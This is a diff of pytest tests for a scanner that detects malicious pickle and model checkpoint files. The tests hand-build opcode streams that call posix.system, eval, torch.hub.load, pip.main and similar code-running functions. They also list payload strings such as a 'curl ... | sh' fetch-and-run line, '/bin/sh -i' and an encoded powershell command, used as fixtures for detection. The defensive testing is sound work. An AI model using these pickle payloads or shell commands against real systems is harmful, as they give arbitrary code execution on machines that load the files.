@@ -89,6 +89,107 @@ def test_truncated_pickle_not_clean():
     assert r.verdict in ("unsafe", "suspicious")
 
 
+def _call(module: str, name: str, arg: str = "1 + 1") -> bytes:
+    """A protocol-2 stream that imports module.name and calls it with one text argument. Written as opcodes: never built from a live object."""
+    a = arg.encode()
+    return b"\x80\x02c" + module.encode() + b"\n" + name.encode() + b"\nX" + struct.pack("<I", len(a)) + a + b"\x85R."
+
+
+@pytest.mark.parametrize("module,name", [("sympy", "sympify"), ("sympy.core.sympify", "sympify"), ("sympy.parsing.sympy_parser", "parse_expr"),
+                                         ("torch.fx.graph_module", "reduce_graph_module"), ("torch.serialization", "load"), ("torch.hub", "load"),
+                                         ("numpy", "load"), ("joblib", "load"), ("pandas", "read_pickle"), ("pydoc", "pipepager"),
+                                         ("cProfile", "run"), ("bdb", "Bdb"), ("pip", "main"), ("dill._dill", "_create_code"), ("io", "open")])
+def test_third_party_functions_that_run_code_are_critical(module, name):
+    """A scanner that only knows os / subprocess / builtins misses library functions that evaluate text or load a second file."""
+    r = m.scan_bytes("model.pt", _call(module, name))
+    codes = {(f.severity, f.code) for f in r.findings}
+    assert r.verdict == "unsafe" and ("critical", "PICKLE_DANGEROUS_GLOBAL") in codes and ("critical", "PICKLE_CALLS_DANGEROUS") in codes, codes
+    assert f"{module}.{name}" in r.imports
+
+
+def test_a_class_from_main_is_high_because_its_code_is_not_in_the_file():
+    """The class's __setstate__ lives in the loading program and runs on load; the file itself imports nothing dangerous."""
+    for main in ("__main__", "__mp_main__"):
+        blob = b"\x80\x02c" + main.encode() + b"\nStateRunner\n)R}X\x03\x00\x00\x00cmdX\x07\x00\x00\x00echo oksb."
+        r = m.scan_bytes("model.pt", blob)
+        assert r.verdict == "unsafe" and [(f.severity, f.code) for f in r.findings] == [("high", "PICKLE_MAIN_GLOBAL")]
+        assert "__setstate__" in r.findings[0].message
+
+
+@pytest.mark.parametrize("text", ["__import__('os').system('id')", "os.system('id')", "subprocess.check_output(['id'])", "eval(compile('1','x','eval'))",
+                                  "bash -c 'id'", "/bin/sh -i", "curl -s http://198.51.100.7/x | sh", "powershell -enc SQBFAFgA"])
+def test_text_that_looks_like_code_is_flagged_even_behind_an_unknown_function(text):
+    r = m.scan_bytes("model.pt", _call("mylib.util", "run", text))
+    assert r.verdict == "unsafe" and any(f.severity == "high" and f.code == "PICKLE_CODE_IN_STRING" for f in r.findings)
+    assert sum(f.code == "PICKLE_CODE_IN_STRING" for f in r.findings) == 1
+
+
+def test_ordinary_text_in_a_checkpoint_is_not_taken_for_code():
+    blob = pickle.dumps({"vocab": ["evaluate", "execute", "system", "shell", "bash", "eval", "exec", "os.path.join", "/usr/bin/python"],
+                         "args": {"cmd": "train.py --epochs 3 --lr 1e-3", "note": "evaluated on the shell dataset"}})
+    r = m.scan_bytes("a.pkl", blob)
+    assert r.verdict == "clean" and r.findings == []
+
+
+def test_a_module_name_fetched_back_from_the_memo_is_the_real_one():
+    """The memo counts every memoized object, not only text. Counting only text shifted the indexes, so a stream that memoizes a dict first and
+    then fetches 'posix' back from the memo was read as 'collections.system' (suspicious) although it calls posix.system."""
+    blob = (b"\x80\x04}\x94\x8c\x05posix\x94\x8c\x0bcollections\x94"         # {} MEMOIZE(0)  'posix' MEMOIZE(1)  'collections' MEMOIZE(2)
+            b"h\x01\x8c\x06system\x94\x93\x94\x8c\x02id\x94\x85\x94R\x94.")   # BINGET 1, 'system', STACK_GLOBAL, ('id',), REDUCE
+    r = m.scan_bytes("a.pkl", blob)
+    assert r.imports == ["posix.system"] and r.verdict == "unsafe"
+    assert {"PICKLE_DANGEROUS_GLOBAL", "PICKLE_CALLS_DANGEROUS"} <= {f.code for f in r.findings}
+
+
+def _real_globals(blob: bytes) -> set[str]:
+    """The globals the real unpickler asks for (the objects are this test's own harmless ones)."""
+    got: set[str] = set()
+
+    class Recorder(pickle.Unpickler):
+        def find_class(self, module, name):
+            got.add(f"{module}.{name}")
+            return super().find_class(module, name)
+
+    Recorder(io.BytesIO(blob)).load()
+    return got
+
+
+def test_the_imports_found_are_exactly_the_ones_the_unpickler_loads():
+    """The simulated stack and memo must give the same module.name pairs as a real load, for every protocol and with shared references."""
+    import collections
+    import datetime
+    import decimal
+    import fractions
+
+    from hypothesis import given, settings
+    from hypothesis import strategies as st
+
+    leaves = st.sampled_from([fractions.Fraction(1, 3), decimal.Decimal("1.5"), datetime.date(2026, 1, 2), datetime.timedelta(seconds=5), 1j,
+                              b"bytes", bytearray(b"ba"), range(4), slice(1, 9), frozenset({1, 2}), {3, 4}, "text", 7, 2.5, None, True,
+                              collections.OrderedDict(a=1), collections.Counter("abca"), collections.deque([1, 2]), struct.Struct("<I").format])
+    tree = st.recursive(leaves, lambda kids: st.one_of(st.lists(kids, max_size=4), st.tuples(kids, kids),
+                                                       st.dictionaries(st.text(max_size=3), kids, max_size=3)), max_leaves=12)
+
+    @settings(max_examples=300, deadline=None)
+    @given(tree, st.integers(0, pickle.HIGHEST_PROTOCOL))
+    def check(obj, proto):
+        shared = [obj, obj, [obj]]                      # the same objects again: fetched back from the memo
+        blob = pickle.dumps(shared, protocol=proto)
+        assert set(m.scan_bytes("a.pkl", blob).imports) == _real_globals(blob)
+
+    check()
+
+
+def test_plain_builtin_types_are_harmless_but_builtin_functions_are_not():
+    """A full PyTorch model pickles builtins.set; that alone must not make a file unsafe."""
+    for proto in (0, 2, 4):
+        r = m.scan_bytes("a.pkl", pickle.dumps({"s": {1, 2}, "f": frozenset([3]), "b": bytearray(b"x"), "c": 1j, "r": range(3), "sl": slice(1, 2)}, protocol=proto))
+        assert r.verdict == "clean", (proto, [(f.code, f.message) for f in r.findings])
+    for name in ("getattr", "eval", "exec", "type", "object", "__import__"):
+        r = m.scan_bytes("a.pkl", b"\x80\x02cbuiltins\n" + name.encode() + b"\n.")
+        assert r.verdict == "unsafe" and r.findings[0].code == "PICKLE_DANGEROUS_GLOBAL", name
+
+
 # ------------------------------------------------------------------ API
 import base64
 import contextlib
